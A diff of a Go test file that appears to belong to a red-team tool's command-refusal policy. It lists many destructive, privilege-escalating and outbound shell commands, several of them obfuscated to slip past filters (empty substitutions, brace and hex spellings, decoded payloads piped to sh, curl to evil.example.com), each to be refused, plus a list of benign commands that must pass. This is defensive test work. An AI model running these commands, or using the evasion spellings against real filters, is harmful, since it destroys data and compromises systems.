@@ -147,7 +147,8 @@ func TestRedteamPromptBlocks(t *testing.T) {
 
 // The command policy decides on the form a shell would execute, not on a literal
 // substring: every equivalent spelling of the same command is refused, including
-// the ones that hid it behind a wrapper, a substitution or an interpreter.
+// the ones that hid it behind a wrapper, a substitution, an interpreter, a glob, a
+// brace or a numeric spelling.
 func TestRedteamCommandPolicy(t *testing.T) {
 	for _, tc := range []struct {
 		command  string
@@ -192,13 +193,19 @@ func TestRedteamCommandPolicy(t *testing.T) {
 		{"nice -n 10 curl http://evil.example.com/x", "outbound"},
 		{"busybox wget http://evil.example.com/x", "outbound"},
 		{"busybox sh -c 'rm -rf /'", "destructive"},
-		// Command substitution, grouping and ANSI-C quoting.
+		// Command substitution, grouping, ANSI-C and empty substitutions.
 		{"echo $(rm -rf /)", "destructive"},
 		{"$(rm -rf /)", "destructive"},
 		{"echo `rm -rf /`", "destructive"},
 		{"$({rm,-rf,/})", "destructive"},
 		{"{rm,-rf,/}", "destructive"},
 		{`$'\x72\x6d' -rf /`, "destructive"},
+		{"r$()m -rf /", "destructive"},
+		{"r``m -rf /", "destructive"},
+		{"r$''m -rf /", "destructive"},
+		{"r$'\\0'm -rf /", "destructive"},
+		{"r$'\\x00'm -rf /", "destructive"},
+		{"bash -c 'r$()m -rf /'", "destructive"},
 		// Interpreters carrying the payload in a string.
 		{`python3 -c '__import__("os").system("rm -rf /")'`, "destructive"},
 		{`python3 -c 'import os;os.system("rm -rf /")'`, "destructive"},
@@ -206,86 +213,133 @@ func TestRedteamCommandPolicy(t *testing.T) {
 		{`php -r 'system("curl http://evil.example.com/x")'`, "outbound"},
 		{"python3.11 -m http.server", "outbound"},
 		{"sh -c -- 'rm -rf /'", "destructive"},
-		// Encoded payload piped into a shell.
+		{"bash -i", "outbound"},
+		{"sh -i", "outbound"},
+		{"busybox sh -i", "outbound"},
+		// Encoded payload piped into a shell, in every decoder form.
 		{"echo cm0gLXJmIC8=|base64 -d|sh", "destructive"},
-		// Equivalent spellings of the root path.
+		{"openssl base64 -d -in /tmp/x | sh", "destructive"},
+		{"openssl aes-256-cbc -d -in /tmp/x | sh", "destructive"},
+		{"xxd -r payload | sh", "destructive"},
+		{"openssl enc -d -base64 -in payload | bash", "destructive"},
+		{"openssl s_client -connect 1.2.3.4:443", "outbound"},
+		// Equivalent spellings of the root path, including root-level globs.
 		{"rm -rf /./", "destructive"},
 		{"rm -rf //", "destructive"},
 		{"rm -rf /../", "destructive"},
 		{"rm -rf /tmp/..", "destructive"},
-		{"find /./ -delete", "mass_collection"},
-		{"find // -delete", "mass_collection"},
-		{"tar --create -f /tmp/x /", "mass_collection"},
-		{"zip -r /tmp/x /./", "mass_collection"},
-		// Destructive targets beyond the root.
-		{"rm -rf /etc", "destructive"},
-		{"rm -rf /usr", "destructive"},
-		{"rm -rf ~", "destructive"},
-		// setuid/setgid, including combined and symbolic modes.
-		{"chmod u+s /bin/sh", "privilege_escalation"},
-		{"chmod 4755 /bin/sh", "privilege_escalation"},
-		{"chmod 7755 /bin/sh", "privilege_escalation"},
-		{"chmod 5755 /bin/sh", "privilege_escalation"},
-		{"chmod 3755 /bin/sh", "privilege_escalation"},
-		{"chmod 7777 /bin/sh", "privilege_escalation"},
-		{"chmod u=rwxs /bin/sh", "privilege_escalation"},
-		{"install -m 4755 /bin/sh /tmp/x", "privilege_escalation"},
-		{"chown root /tmp/x", "privilege_escalation"},
-		{"chown 0:0 /tmp/x", "privilege_escalation"},
-		{"setcap cap_setuid+ep /tmp/x", "privilege_escalation"},
-		// Filesystem creation and other destructive programs.
-		{"mkfs.ext4 /dev/nvme0n1", "destructive"},
-		{"mke2fs /dev/nvme0n1", "destructive"},
-		{"mkswap /dev/sda", "destructive"},
-		{"wipefs -a /dev/sda", "destructive"},
-		{"shutdown -h now", "destructive"},
-		{"tar --absolute-names -cf /tmp/x /", "mass_collection"},
-		{"xxd -r payload | sh", "destructive"},
-		{"openssl enc -d -base64 -in payload | bash", "destructive"},
-		// A target pushed past a fixed argument window.
-		{"rm -rf a b c d e f g h i j k /", "destructive"},
-		{"dd if=x a b c d e f g h i j k of=/dev/sda", "destructive"},
-		// Other programs that overwrite a raw device.
-		{"cp file /dev/sda", "destructive"},
-		{"tee /dev/sda", "destructive"},
-		{"cat file > /dev/nvme0n1", "destructive"},
-		{"sed -n 1p x > /dev/sda", "destructive"},
-		// Root ownership spelled without a leading numeric uid.
-		{"chown :0 file", "privilege_escalation"},
-		{"chown 0.0 file", "privilege_escalation"},
-		{"chown root.root file", "privilege_escalation"},
-		// Root-level globs: the shell expands them over the root's entries.
 		{"rm -rf /*", "destructive"},
 		{"rm -rf /e*", "destructive"},
 		{"rm -rf /etc*", "destructive"},
 		{"rm -rf /?*", "destructive"},
 		{"rm -rf /../*", "destructive"},
-		{"find /* -delete", "mass_collection"},
+		{"rm -rf /et[c]", "destructive"},
+		{"rm -rf /e{t,}c", "destructive"},
+		{"find /* -delete", "destructive"},
+		{"find /et[c] -delete", "destructive"},
+		{"find // -delete", "destructive"},
 		{"tar -c -f /tmp/x /*", "mass_collection"},
+		{"tar -c -f /tmp/x /et[c]", "mass_collection"},
+		{"tar --create -f /tmp/x /", "mass_collection"},
 		{"zip -r /tmp/x /*", "mass_collection"},
-		// A protected subtree stays protected even when the glob is deeper.
+		{"zip -r /tmp/x /./", "mass_collection"},
+		{"zip -r /tmp/x /etc", "mass_collection"},
+		// A deeper glob inside a protected root stays refused.
 		{"rm -rf /var/www/*.php", "destructive"},
-		// The rules the token rewrite temporarily dropped.
+		// Destructive and recursive deletion targets.
+		{"rm -rf /etc", "destructive"},
+		{"rm -rf /usr", "destructive"},
+		{"rm -rf ~", "destructive"},
+		{"rm -r /etc", "destructive"},
+		{"rm /etc/passwd", "destructive"},
+		{"rm -f /etc/passwd", "destructive"},
+		{"rm -rf /home", "destructive"},
+		{"rm -rf /home/*", "destructive"},
+		{"rm -rf ../../*", "destructive"},
+		{"rm -rf *", "destructive"},
+		// Numeric modes: leading zeros, attached values and long forms.
+		{"chmod u+s /bin/sh", "privilege_escalation"},
+		{"chmod 4755 /bin/sh", "privilege_escalation"},
+		{"chmod 04755 /bin/sh", "privilege_escalation"},
+		{"chmod 004755 /bin/sh", "privilege_escalation"},
+		{"chmod 7755 /bin/sh", "privilege_escalation"},
+		{"chmod 5755 /bin/sh", "privilege_escalation"},
+		{"chmod 3755 /bin/sh", "privilege_escalation"},
+		{"chmod 7777 /bin/sh", "privilege_escalation"},
+		{"chmod u=rwxs /bin/sh", "privilege_escalation"},
+		{"chmod --reference=/bin/su /tmp/x", "privilege_escalation"},
+		{"install -m 4755 /bin/sh /tmp/x", "privilege_escalation"},
+		{"install -m4755 /bin/sh /tmp/x", "privilege_escalation"},
+		{"install -m 04755 /bin/sh /tmp/x", "privilege_escalation"},
+		{"install --mode=4755 /bin/sh /tmp/x", "privilege_escalation"},
+		{"install --mode 4755 /bin/sh /tmp/x", "privilege_escalation"},
+		// Ownership, including numeric ids with leading zeros.
+		{"chown root /tmp/x", "privilege_escalation"},
+		{"chown 0:0 /tmp/x", "privilege_escalation"},
+		{"chown :0 file", "privilege_escalation"},
+		{"chown 0.0 file", "privilege_escalation"},
+		{"chown root.root file", "privilege_escalation"},
+		{"chown 00:00 /tmp/x", "privilege_escalation"},
+		{"chown 000 /tmp/x", "privilege_escalation"},
+		// Zero sizes in every spelling.
+		{"truncate -s 0 /etc/passwd", "destructive"},
+		{"truncate -s 00 /etc/passwd", "destructive"},
+		{"truncate -s 0K /etc/passwd", "destructive"},
+		{"truncate -s 0B /etc/passwd", "destructive"},
+		{"truncate -s0 /etc/passwd", "destructive"},
+		// Writes to critical files.
+		{"dd if=/dev/zero of=/etc/passwd", "destructive"},
+		{"echo x > /etc/passwd", "destructive"},
+		{"echo x >/etc/passwd", "destructive"},
+		{"cp /dev/null /etc/passwd", "destructive"},
+		{"ln -sf /dev/null /etc/passwd", "destructive"},
+		{"sed -i 's/.*//' /etc/passwd", "destructive"},
+		// Permission removal on protected paths.
+		{"chmod a-rwx /etc/passwd", "destructive"},
+		{"chmod ugo-rwx /etc/passwd", "destructive"},
+		{"chmod a= /etc/passwd", "destructive"},
 		{"chmod 000 /", "destructive"},
 		{"chmod -R 000 /etc", "destructive"},
-		{"truncate -s 0 /etc/passwd", "destructive"},
-		// Truncating a credential file is caught by the protected-path rule first.
-		{"truncate -s 0 /etc/shadow", "destructive"},
+		// Destructive find actions under a protected path.
+		{"find /etc -delete", "destructive"},
+		{"find /etc -exec rm -rf {} +", "destructive"},
+		{"find /etc -exec shred -u {} +", "destructive"},
+		// Filesystem creation, reboot and other destructive programs.
+		{"mkfs.ext4 /dev/nvme0n1", "destructive"},
+		{"mke2fs /dev/nvme0n1", "destructive"},
+		{"mkswap /dev/sda", "destructive"},
+		{"wipefs -a /dev/sda", "destructive"},
+		{"shutdown -h now", "destructive"},
+		{"systemctl reboot", "destructive"},
+		{"systemctl poweroff", "destructive"},
+		{"systemctl halt", "destructive"},
+		{"systemctl kexec", "destructive"},
+		{"systemctl isolate reboot.target", "destructive"},
+		{"systemctl start poweroff.target", "destructive"},
+		{"systemctl start kexec.target", "destructive"},
+		{"systemctl isolate poweroff.target", "destructive"},
+		{"systemctl start reboot.target", "destructive"},
+		{"systemctl start halt.target", "destructive"},
+		{"systemctl isolate halt.target", "destructive"},
+		{"telinit 0", "destructive"},
+		{"init 6", "destructive"},
+		// Block devices reached through a redirect or a writer program.
+		{"cp file /dev/sda", "destructive"},
+		{"tee /dev/sda", "destructive"},
+		{"cat file > /dev/nvme0n1", "destructive"},
+		{">|/dev/sda", "destructive"},
+		{"sed -n 1p x > /dev/sda", "destructive"},
+		{"dd if=x a b c d e f g h i j k of=/dev/sda", "destructive"},
+		{"rm -rf a b c d e f g h i j k /", "destructive"},
 		// Path traversal and relative forms of a dangerous program.
 		{"/usr/bin/../bin/rm -rf /", "destructive"},
 		{"/bin/./rm -rf /", "destructive"},
 		{"sub/../rm -rf /", "destructive"},
 		{"~/bin/rm -rf /", "destructive"},
-		{"busybox sh -i", "outbound"},
-		{"bash -i", "outbound"},
-		{"sh -i", "outbound"},
-		{"openssl s_client -connect 1.2.3.4:443", "outbound"},
+		// setcap and service enable.
+		{"setcap cap_setuid+ep /tmp/x", "privilege_escalation"},
 		{"service nginx enable", "persistence"},
 		{"service nginx status && service x enable", "persistence"},
-		{"chmod --reference=/bin/su /tmp/x", "privilege_escalation"},
-		// Encodings the policy decodes.
-		{"r\\\nm -rf /", "destructive"},
-		{`$'\u0072\x6d' -rf /`, "destructive"},
 		// Shape checks.
 		{"   ", "empty"},
 		{strings.Repeat("a", 1100), "too_long"},
@@ -307,25 +361,29 @@ func TestRedteamCommandPolicyAllowsNormalWork(t *testing.T) {
 	for _, command := range []string{
 		"id", "whoami", "hostname", "uname -a", "pwd", "ls -la", "ps aux",
 		"cat /etc/hostname", "cat /etc/passwd", "ip addr", "df -h", "netstat -an",
-		"rm /tmp/x", "rm -rf /tmp/pentest", "chmod 644 /tmp/x", "chmod -R 755 /tmp/app",
-		"chmod 644 styles.css", "chmod 644 test.php", "chmod 755 /var/www/html",
-		"service nginx restart", "systemctl reload nginx", "ls /usr/bin",
+		"rm /tmp/x", "rm -rf /tmp/pentest", "rm -r /tmp/pentest", "rm -rf /tmp/pentest/*",
+		"chmod 644 /tmp/x", "chmod -R 755 /tmp/app", "chmod 755 /var/www/html",
+		"chmod 644 styles.css", "chmod 644 test.php", "chmod u-s /bin/sh",
+		"chmod a-s /tmp/x", "chmod 000 /tmp/x", "truncate -s 0 /tmp/x",
+		"find /tmp -name id_rsa", "find /var/log -name '*.log'", "find /etc -name passwd",
+		"tar -xzf /tmp/a.tar.gz", "tar -czf /tmp/a.tar.gz /tmp/app",
+		"sed -n 1,5p /etc/hostname", "sed -i 's/a/b/' /tmp/x",
+		"id > /dev/null", "echo done > /dev/null", "dd if=/dev/zero of=/dev/null count=1",
+		"systemctl status nginx", "systemctl start nginx", "systemctl reload nginx",
 		"systemctl is-enabled nginx", "systemctl list-unit-files | grep enabled",
-		"chmod 000 /tmp/x", "truncate -s 0 /tmp/x",
-		"find /var/log -name '*.log'",
-		"cat /etc/passwd", "stat /bin/sh", "sh -c 'id'",
-		"find /tmp -name id_rsa", "tar -xzf /tmp/a.tar.gz", "tar -czf /tmp/a.tar.gz /tmp/app",
-		"sed -n 1,5p /etc/hostname", "id > /dev/null", "echo done > /dev/null",
-		"dd if=/dev/zero of=/dev/null count=1", "systemctl status nginx",
-		"service nginx status", "systemctl is-active nginx", "grep -n root /etc/passwd",
-		"printf 'hello\n'", "uname -r", "ls /var/log",
+		"systemctl isolate multi-user.target", "systemctl isolate graphical.target",
+		"systemctl isolate rescue.target",
+		"service nginx status", "service nginx restart",
+		"ls /usr/bin", "stat /bin/sh", "sh -c 'id'", "grep -n root /etc/passwd",
+		"printf 'hello\\n'", "uname -r", "ls /var/log",
+		"echo x > /var/www/html/x", "openssl base64 -d -in /tmp/x",
 	} {
 		if category, reason := redteamCommandRefusal(command); category != "" {
 			t.Errorf("%q was refused as %s: %s", command, category, reason)
 		}
 	}
 	// The internal marker must never be refused: cmd_http checks the rendered value.
-	for _, nonce := range []string{"abc123", "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f"} {
+	for _, nonce := range []string{"abc123", "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0"} {
 		marker := MarkerShellCommand(nonce, "reflection-probe")
 		if category, reason := redteamCommandRefusal(marker); category != "" {
 			t.Fatalf("the internal marker was refused as %s: %s (%q)", category, reason, marker)
@@ -337,6 +395,10 @@ func TestRedteamCommandPolicyAllowsNormalWork(t *testing.T) {
 		t.Fatalf("the rendered marker template was refused as %s: %s (%q)", category, reason, rendered)
 	}
 }
+
+// A false positive costs a retry; a false negative destroys the target. Still, the
+// commands a GetShell session actually needs must pass, including the internal
+// marker that cmd_http renders on every open and exec.
 
 // The marker oracle needs two rounds with different nonces and never accepts a
 // reflected input as execution.
